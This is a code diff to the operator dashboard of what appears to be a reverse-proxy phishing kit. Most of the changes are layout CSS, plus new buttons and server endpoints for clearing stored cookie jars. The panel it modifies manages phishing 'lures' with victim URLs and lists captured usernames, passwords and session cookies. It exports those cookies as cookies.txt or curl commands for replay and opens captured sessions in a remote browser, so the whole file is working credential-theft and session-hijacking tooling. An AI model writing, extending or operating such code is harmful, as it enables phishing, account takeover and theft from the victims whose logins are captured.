@@ -434,8 +434,8 @@ main{display:flex;flex-direction:column;min-width:0;min-height:0}
   background:linear-gradient(140deg,var(--brand),var(--brand-2));box-shadow:var(--inset)}
 .avatar:hover{filter:brightness(1.08)}
 /* ---------------- content ---------------- */
-.content{flex:1;min-height:0;overflow:auto;overscroll-behavior:contain;padding:22px 24px 60px}
-.view{display:flex;flex-direction:column;gap:18px;max-width:1500px;margin:0 auto;animation:viewIn .34s cubic-bezier(.22,.61,.36,1)}
+.content{flex:1;min-height:0;overflow-y:auto;overflow-x:hidden;overscroll-behavior:contain;padding:22px 24px 60px}
+.view{display:flex;flex-direction:column;gap:18px;max-width:1500px;min-width:0;margin:0 auto;animation:viewIn .34s cubic-bezier(.22,.61,.36,1)}
 @keyframes viewIn{from{opacity:0;transform:translateY(9px)}to{opacity:1;transform:none}}
 .grid{display:grid;gap:16px}
 .kpis{grid-template-columns:repeat(auto-fit,minmax(180px,1fr))}
@@ -457,15 +457,15 @@ main{display:flex;flex-direction:column;min-width:0;min-height:0}
 .panel .pad{padding:16px}
 .split{display:grid;grid-template-columns:1.35fr 1fr;gap:16px}
 @media(max-width:1080px){.split{grid-template-columns:1fr}}
-table{border-collapse:collapse;width:100%}
-th,td{text-align:left;padding:10px 16px;border-bottom:1px solid var(--line);font-size:13px;vertical-align:middle}
+table{border-collapse:collapse;width:100%;table-layout:auto}
+th,td{text-align:left;padding:9px 12px;border-bottom:1px solid var(--line);font-size:13px;vertical-align:middle;min-width:0;overflow-wrap:anywhere}
 th{color:var(--text-3);font-size:10.5px;text-transform:uppercase;letter-spacing:.06em;font-weight:600;position:sticky;top:0;z-index:2;background:color-mix(in oklab,var(--panel) 94%,transparent);backdrop-filter:blur(8px)}
 tbody tr{transition:background .12s}
 tbody tr:hover{background:color-mix(in oklab,var(--panel-3) 55%,transparent)}
 tbody tr.click{cursor:pointer}
 tbody tr.ready td:first-child{box-shadow:inset 3px 0 0 var(--ready)}
 tbody tr.creds:not(.ready) td:first-child{box-shadow:inset 3px 0 0 var(--ok)}
-td .actions{display:flex;gap:6px;justify-content:flex-end;opacity:0;transition:opacity .15s}
+td .actions{display:flex;gap:6px;justify-content:flex-end;flex-wrap:wrap;opacity:1;transition:opacity .15s}
 tr:hover td .actions{opacity:1}
 .scroll{max-height:calc(100vh - 270px);overflow:auto}
 .mono{font-family:var(--mono);font-variant-ligatures:none;font-size:12px}
@@ -501,7 +501,7 @@ select{cursor:pointer;appearance:none;padding-right:30px;background-image:linear
 .chk input:checked{background:color-mix(in oklab,var(--ok) 40%,var(--panel-2));border-color:color-mix(in oklab,var(--ok) 50%,transparent)}
 .chk input:checked::after{left:17px;background:var(--ok)}
 code{background:var(--panel-3);border:1px solid var(--line);border-radius:6px;padding:1px 6px;font-family:var(--mono);font-size:12px}
-.kv{display:grid;grid-template-columns:max-content 1fr;gap:4px 18px;font-size:12.5px}
+.kv{display:grid;grid-template-columns:max-content minmax(0,1fr);gap:4px 18px;font-size:12.5px}
 .kv .k{color:var(--text-3)}
 .kv .v{font-variant-numeric:tabular-nums}
 .empty{display:flex;flex-direction:column;align-items:center;gap:10px;padding:42px 20px;color:var(--text-3);text-align:center}
@@ -526,8 +526,8 @@ code{background:var(--panel-3);border:1px solid var(--line);border-radius:6px;pa
   transform:translateX(103%);transition:transform .32s cubic-bezier(.22,.61,.36,1)}
 .sheet.open{transform:none}
 .sheet .sh{padding:16px 18px;border-bottom:1px solid var(--line);display:flex;align-items:center;gap:12px}
-.sheet .sb{padding:18px;overflow:auto;flex:1}
-.sheet .sf{padding:13px 18px;border-top:1px solid var(--line);display:flex;gap:8px;flex-wrap:wrap;background:color-mix(in oklab,var(--panel) 80%,transparent)}
+.sheet .sb{padding:18px;overflow:auto;flex:1;overflow-wrap:anywhere}
+.sheet .sf{padding:13px 18px;border-top:1px solid var(--line);display:flex;gap:8px;flex-wrap:wrap;background:var(--panel)}
 .tabs{display:flex;gap:4px;padding:4px;background:var(--panel-2);border:1px solid var(--line);border-radius:11px}
 .tabs button{border:0;background:transparent;color:var(--text-3);font-size:12.5px;font-weight:600;padding:6px 13px;border-radius:8px;cursor:pointer;transition:.15s}
 .tabs button:hover{color:var(--text)}
@@ -587,13 +587,15 @@ body{-webkit-tap-highlight-color:transparent}
   .card{padding:13px;border-radius:12px}
   .kpi .val{font-size:22px}
   .kpi .ic{width:30px;height:30px}
-  /* wide tables scroll horizontally instead of squashing */
+  /* wide tables keep their columns but wrap instead of scrolling sideways */
   .scroll{max-height:none;overflow:visible}
-  .panel>.pb{overflow-x:auto;overflow-y:clip;-webkit-overflow-scrolling:touch}
-  table{min-width:680px}
+  .panel>.pb{overflow-x:hidden;overflow-y:clip;-webkit-overflow-scrolling:touch}
+  table{min-width:0}
   th{position:static}
-  th,td{padding:10px 12px}
-  td .actions{opacity:1}
+  th,td{padding:9px 10px}
+  td .actions{opacity:1;justify-content:flex-start}
+  .col-opt{display:none}
+  .btn.sm .lbl{display:none}
   .panel>.ph{flex-wrap:wrap;gap:9px}
   .panel>.ph>.pill,.panel>.ph>.spacer{order:9}
   .tabs{width:100%}
@@ -614,7 +616,8 @@ body{-webkit-tap-highlight-color:transparent}
 }
 @media(max-width:430px){
   .kpis{grid-template-columns:1fr 1fr}
-  table{min-width:600px}
+  .kv{grid-template-columns:1fr;gap:0}
+  .kv .k{margin-top:8px}
 }
 </style></head>
 <body>
@@ -915,18 +918,19 @@ body{-webkit-tap-highlight-color:transparent}
         '<label class="chk"><input type="checkbox" id="fReady" ' + (S.f.ready ? 'checked' : '') + '> Ready</label>' +
         '<label class="chk"><input type="checkbox" id="fCreds" ' + (S.f.creds ? 'checked' : '') + '> Creds</label>' +
         '<select id="fSort"><option value="last_seen"' + (S.f.sort === 'last_seen' ? ' selected' : '') + '>Newest</option><option value="creds_count"' + (S.f.sort === 'creds_count' ? ' selected' : '') + '>Most creds</option><option value="cookie_count"' + (S.f.sort === 'cookie_count' ? ' selected' : '') + '>Most cookies</option></select>' +
-      '</div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th></th><th>id</th><th>phishlet</th><th>account</th><th>ip</th><th>cookies</th><th>status</th><th>seen</th><th></th></tr></thead><tbody>' +
+        '<button class="btn ghost sm" data-clear-all title="Delete every stored cookie jar">' + ic('cookie', 13) + 'Clear all cookies</button>' +
+      '</div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th></th><th>id</th><th class="col-opt">phishlet</th><th>account</th><th class="col-opt">ip</th><th>cookies</th><th class="col-opt">status</th><th>seen</th><th></th></tr></thead><tbody>' +
         (rows.length ? rows.map(function (s) {
           return '<tr class="click ' + (s.ready ? 'ready' : s.hasCreds ? 'creds' : '') + '" data-sid="' + escx(s.id) + '">' +
             '<td style="width:36px">' + avatar(s.user || s.host || s.ip || s.id, 'avatar-sm') + '</td>' +
             '<td class="mono">' + escx(s.short) + (s.ready ? ' <span class="badge ready">READY</span>' : '') + '</td>' +
-            '<td>' + escx(s.phishlet) + '</td>' +
+            '<td class="col-opt">' + escx(s.phishlet) + '</td>' +
             '<td>' + (s.user ? '<b title="' + escx(s.user) + '">' + escx(s.user) + '</b>' + (s.pass ? ' <span class="badge ok" title="password captured">pw</span>' : '') : '<span class="dim tiny">no login captured</span>') + '<div class="tiny dim">' + escx(s.host || s.ip || '—') + '</div></td>' +
-            '<td class="mono dim">' + escx(s.ip || '—') + '</td>' +
+            '<td class="mono dim col-opt">' + escx(s.ip || '—') + '</td>' +
             '<td class="mono tnum">' + (s.cookie_count || 0) + '</td>' +
-            '<td><span class="badge ' + (s.hasCreds ? 'ok' : 'dim') + '">' + escx(s.status) + '</span></td>' +
+            '<td class="col-opt"><span class="badge ' + (s.hasCreds ? 'ok' : 'dim') + '">' + escx(s.status) + '</span></td>' +
             '<td class="dim mono tnum">' + relAgo(s.last_seen) + '</td>' +
-            '<td><div class="actions"><button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + 'Live</button><button class="btn ghost sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser (noVNC)">' + ic('window', 13) + 'Browser</button><button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td>' +
+            '<td><div class="actions"><button class="btn sm" data-live="' + escx(s.id) + '">' + ic('external', 13) + '<span class="lbl">Live</span></button><button class="btn ghost sm" data-sb="' + escx(s.id) + '" title="Open in an isolated browser (noVNC)">' + ic('window', 13) + '<span class="lbl">Browser</span></button><button class="btn ghost sm" data-del="' + escx(s.id) + '" title="Delete session">' + ic('trash', 13) + '</button></div></td>' +
           '</tr>';
         }).join('') : '<tr><td colspan="9">' + emptyState('sessions', 'No matching sessions', 'Adjust the filters or search.') + '</td></tr>') +
       '</tbody></table></div></section>';
@@ -937,7 +941,7 @@ body{-webkit-tap-highlight-color:transparent}
       '<section class="panel"><div class="ph">' + ic('lures', 16) + '<h2>Lures</h2><span class="pill">' + S.lures.length + '</span><span class="spacer"></span><button class="btn" id="mintBtn">' + ic('plus', 15) + 'New lure</button></div><div class="pb"><table><thead><tr><th>label</th><th>phishlet</th><th>victim URL</th><th>uses</th><th>created</th><th></th></tr></thead><tbody>' +
         (S.lures.length ? S.lures.slice().sort(function (a, b) { return (b.createdAt || 0) - (a.createdAt || 0); }).map(function (l) {
           return '<tr><td><b>' + escx(l.label || '—') + '</b></td><td>' + escx(l.phishlet) + '</td>' +
-            '<td class="mono" style="max-width:420px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap"><a href="' + escx(l.url) + '" target="_blank">' + escx(l.url) + '</a></td>' +
+            '<td class="mono" style="word-break:break-all"><a href="' + escx(l.url) + '" target="_blank">' + escx(l.url) + '</a></td>' +
             '<td class="tnum dim">' + (l.uses != null ? l.uses : 0) + (l.maxUses ? ' / ' + l.maxUses : '') + '</td>' +
             '<td class="dim mono">' + relAgo(l.createdAt) + '</td>' +
             '<td><div class="actions"><button class="btn ghost sm" data-copy="' + escx(l.url) + '">' + ic('copy', 13) + 'Copy</button><button class="btn danger sm" data-revoke="' + escx(l.token) + '">' + ic('trash', 13) + '</button></div></td></tr>';
@@ -1006,7 +1010,7 @@ body{-webkit-tap-highlight-color:transparent}
     return '<section class="panel"><div class="ph">' + ic('logs', 16) + '<h2>Request log</h2><span class="pill">' + S.logs.length + '</span><span class="spacer"></span><label class="chk"><input type="checkbox" id="logFollow" checked> Follow</label></div><div class="pb scroll" data-keep="scroll"><table><thead><tr><th>time</th><th></th><th>host</th><th>url</th><th>note</th></tr></thead><tbody>' +
       (S.logs.length ? S.logs.map(function (r) {
         var cl = r.status >= 500 ? 'bad' : r.status >= 400 ? 'warn' : 'dim';
-        return '<tr><td class="mono dim">' + clock(r.at).slice(11) + '</td><td><span class="badge ' + cl + '">' + escx(r.method) + ' ' + escx(r.status) + '</span></td><td>' + escx(r.host) + '</td><td class="mono dim" style="max-width:520px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">' + escx(String(r.url || '').slice(0, 80)) + '</td><td class="dim tiny">' + escx(r.note || '') + '</td></tr>';
+        return '<tr><td class="mono dim">' + clock(r.at).slice(11) + '</td><td><span class="badge ' + cl + '">' + escx(r.method) + ' ' + escx(r.status) + '</span></td><td>' + escx(r.host) + '</td><td class="mono dim" style="max-width:520px;word-break:break-all">' + escx(String(r.url || '').slice(0, 80)) + '</td><td class="dim tiny">' + escx(r.note || '') + '</td></tr>';
       }).join('') : '<tr><td colspan="5">' + emptyState('logs', 'No requests logged', 'Traffic appears here as victims arrive.') + '</td></tr>') +
       '</tbody></table></div></section>';
   }
@@ -1219,6 +1223,7 @@ body{-webkit-tap-highlight-color:transparent}
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=cookies.txt"><span class="ic">' + ic('download', 14) + '</span>cookies.txt</a>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=curl"><span class="ic">' + ic('terminal', 14) + '</span>curl</a>' +
       '<a class="btn ghost" href="/api/export/' + escx(d.id) + '?format=json"><span class="ic">' + ic('braces', 14) + '</span>json</a>' +
+      '<button class="btn ghost" data-clear-cookies="' + escx(d.id) + '" title="Delete the stored cookie jar for this session (the session and creds stay)">' + ic('cookie', 14) + 'Clear cookies</button>' +
       '<button class="btn danger" data-del="' + escx(d.id) + '"><span class="ic">' + ic('trash', 14) + '</span>Delete</button>';
   }
 
@@ -1441,6 +1446,26 @@ body{-webkit-tap-highlight-color:transparent}
     }
     var rv = t.closest && t.closest('[data-reveal]'); if (rv) { var sp = rv.parentElement.querySelector('[data-secret]'); if (rv.dataset.shown === '1') { sp.textContent = '••••••••'; rv.dataset.shown = ''; rv.textContent = 'show'; } else { sp.textContent = rv.dataset.reveal; rv.dataset.shown = '1'; rv.textContent = 'hide'; } return; }
     var rev = t.closest && t.closest('[data-revoke]'); if (rev) { ev.preventDefault(); return confirmModal('Revoke lure?', 'New victims using it will get the decoy.', async function () { try { await api('/api/lure/revoke', { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify({ token: rev.dataset.revoke }) }); toast('Lure revoked', 'ok'); await refreshLures(); render(); } catch (e) { toast('Revoke failed', 'bad'); } }); }
+    var ca = t.closest && t.closest('[data-clear-cookies]'); if (ca) {
+      ev.preventDefault(); var cid = ca.dataset.clearCookies;
+      return confirmModal('Clear all cookies?', 'Deletes every stored cookie snapshot for this session. Credentials and the session row stay; replays stop working until it is recaptured.', async function () {
+        try {
+          var r = await api('/api/session/' + encodeURIComponent(cid) + '/clear-cookies', { method: 'POST' });
+          toast('Cookies cleared', 'ok', (r.snapshots || 0) + ' snapshot(s)');
+          await refreshSessions(); lastSig = ''; render(true); if (S.drawer === cid) openSession(cid);
+        } catch (e) { toast('Clear failed', 'bad', e.message); }
+      });
+    }
+    var call = t.closest && t.closest('[data-clear-all]'); if (call) {
+      ev.preventDefault();
+      return confirmModal('Clear all cookies everywhere?', 'Wipes every stored cookie jar in this install. Sessions and credentials stay. Nothing can be replayed until it is recaptured.', async function () {
+        try {
+          var r = await api('/api/cookies/clear-all', { method: 'POST' });
+          toast('All cookies cleared', 'ok', (r.sessions || 0) + ' session(s)');
+          await refreshSessions(); lastSig = ''; render(true);
+        } catch (e) { toast('Clear failed', 'bad', e.message); }
+      });
+    }
     var dl = t.closest && t.closest('[data-del]'); if (dl) { ev.preventDefault(); var did = dl.dataset.del; return confirmModal('Delete session?', 'Removes this capture and its jars.', async function () { try { await api('/api/session/' + encodeURIComponent(did) + '/delete', { method: 'POST' }); S.sessions = S.sessions.filter(function (s) { return s.id !== did; }); if (S.drawer === did) closeDrawer(); toast('Session deleted', 'ok'); render(); } catch (e) { toast('Delete failed', 'bad', e.message); } }); }
     var dcm = t.closest && t.closest('[data-dcmail]'); if (dcm) { ev.preventDefault(); return dcMail(dcm.dataset.dcmail); }
     var row = t.closest && t.closest('tr[data-sid]'); if (row && !t.closest('button') && !t.closest('a')) return openSession(row.dataset.sid);
@@ -1635,6 +1660,21 @@ const admin = http.createServer(async (req, res) => {
     const list = withReady(engine.listSessions(500, 0));
     const creds = credsForMany(list.map((s) => s.id));
     return json(list.map((s) => sessionView(s, creds.get(s.id))));
+  }
+  if (u.pathname === '/api/cookies/clear-all') {
+    try {
+      const r = engine.clearAllCookies();
+      console.log(`${ts()} [admin] cleared cookies on ${r.sessions} session(s)`);
+      return json(r);
+    } catch (err) { return json({ error: err.message }, 400); }
+  }
+  if (u.pathname.startsWith('/api/session/') && u.pathname.endsWith('/clear-cookies')) {
+    const id = decodeURIComponent(u.pathname.slice('/api/session/'.length, -'/clear-cookies'.length));
+    try {
+      const r = engine.clearSessionCookies(id);
+      console.log(`${ts()} [admin] cleared cookies for ${id}`);
+      return json(r);
+    } catch (err) { return json({ error: err.message }, 400); }
   }
   if (u.pathname.startsWith('/api/session/') && u.pathname.endsWith('/delete')) {
     const id = decodeURIComponent(u.pathname.slice('/api/session/'.length, -'/delete'.length));
